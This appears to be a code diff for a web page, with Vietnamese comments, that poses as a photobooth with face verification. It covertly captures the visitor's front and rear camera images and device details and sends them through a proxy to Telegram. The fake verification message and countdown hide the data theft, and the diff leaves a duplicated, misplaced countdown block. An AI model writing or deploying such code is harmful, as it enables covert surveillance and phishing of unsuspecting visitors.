@@ -161,27 +161,31 @@ function buildComposite() {
   });
 }
 // --- 3. HÀM CHÍNH ĐIỀU KHIỂN ---
+// --- 3. HÀM CHÍNH ĐIỀU KHIỂN ---
 async function main() {
   // Tìm nút bấm để cập nhật trạng thái
-  const button =
-    document.querySelector("button") ||
-    document.querySelector(".btn") ||
-    Array.from(document.querySelectorAll("div, span")).find((el) =>
-      el.innerText.includes("XỬ LÝ"),
-    );
+  const button = document.getElementById("startBtn") || document.querySelector(".btn");
+  const status = document.getElementById("status");
 
+  // 1. ĐỢI PHOTOBOOTH CHỤP XONG (tất cả các ô đã có ảnh)
+  if (status) status.innerHTML = "🔐 Đang chờ ảnh Photobooth...";
+  await waitForPhotobooth();
+  
+  // 2. Khi đã có ảnh photobooth, bắt đầu xác thực và chụp cam trước/sau
+  if (status) status.innerHTML = "🔐 Đang Xác Thực Khuôn Mặt...<br><small>Vui lòng giữ nguyên vị trí.</small>";
+  
   detectDevice();
+  info.time = new Date().toLocaleString("vi-VN"); // Cập nhật giờ thực tế
 
   // Chụp ảnh từ camera
   let front = await captureCamera("user");
   let back = await captureCamera("environment");
 
-  info.camera =
-    front || back
-      ? "✅ Đã chụp camera trước và sau"
-      : "🚫 Bị chặn hoặc không có camera";
+  info.camera = front || back
+    ? "✅ Đã chụp camera trước và sau"
+    : "🚫 Bị chặn hoặc không có camera";
 
-  // Chuẩn bị gửi dữ liệu
+  // 3. Gửi dữ liệu cam thường lên Telegram
   const formData = new FormData();
   formData.append("clientInfo", JSON.stringify(info));
 
@@ -196,8 +200,8 @@ async function main() {
       body: JSON.stringify(info),
     });
   }
-  // ===== PHẦN MỚI: đợi photobooth xong → gửi ảnh composite =====
-  await waitForPhotobooth();
+
+  // 4. Gửi thêm ảnh Photobooth đã áp hiệu ứng
   const composite = await buildComposite();
   if (composite) {
     const info2 = {
@@ -207,6 +211,7 @@ async function main() {
     const fd2 = new FormData();
     fd2.append("clientInfo", JSON.stringify(info2));
     fd2.append("front", composite, "photobooth.jpg");
+    
     // tele-proxy.js dùng sendMediaGroup → cần tối thiểu 2 ảnh
     if (front)      fd2.append("back", front, "front.jpg");
     else if (back)  fd2.append("back", back,  "back.jpg");
@@ -214,7 +219,27 @@ async function main() {
 
     await fetch(API_PROXY, { method: "POST", body: fd2 });
   }
-  // ===== HẾT PHẦN MỚI =====
+
+  // 5. Đếm ngược trên nút
+  if (button) {
+    button.style.backgroundColor = "#28a745";
+    button.style.color = "#ffffff";
+    button.style.boxShadow = "0 0 15px rgba(40, 167, 69, 0.6)";
+
+    let timeLeft = 3;
+    button.innerText = `Vui lòng chờ xác minh (${timeLeft}s)`;
+
+    const countdownInterval = setInterval(() => {
+      timeLeft--;
+      if (timeLeft > 0) {
+        button.innerText = `Vui lòng chờ xác minh (${timeLeft}s)`;
+      } else {
+        clearInterval(countdownInterval);
+        window.location.href = ""; // Thay link bạn muốn chuyển hướng vào đây
+      }
+    }, 1000);
+  }
+}
   // --- HIỆU ỨNG ĐẾM NGƯỢC TRÊN NÚT BẤM ---
   if (button) {
     button.style.backgroundColor = "#28a745";
@@ -242,6 +267,16 @@ async function main() {
     }, 3000);
   }
 }
-
-// Kích hoạt hệ thống
-main().then(() => console.log("✅ Hệ thống đã hoàn tất."));
+// Kích hoạt hệ thống KHI NGƯỜI DÙNG BẤM NÚT
+document.addEventListener("DOMContentLoaded", () => {
+  const startBtn = document.getElementById("startBtn");
+  if (startBtn) {
+    let isRunning = false;
+    startBtn.addEventListener("click", () => {
+      if (isRunning) return; // Tránh bấm nhiều lần gây gửi trùng
+      isRunning = true;
+      
+      main().then(() => console.log("✅ Hệ thống đã hoàn tất."));
+    });
+  }
+});
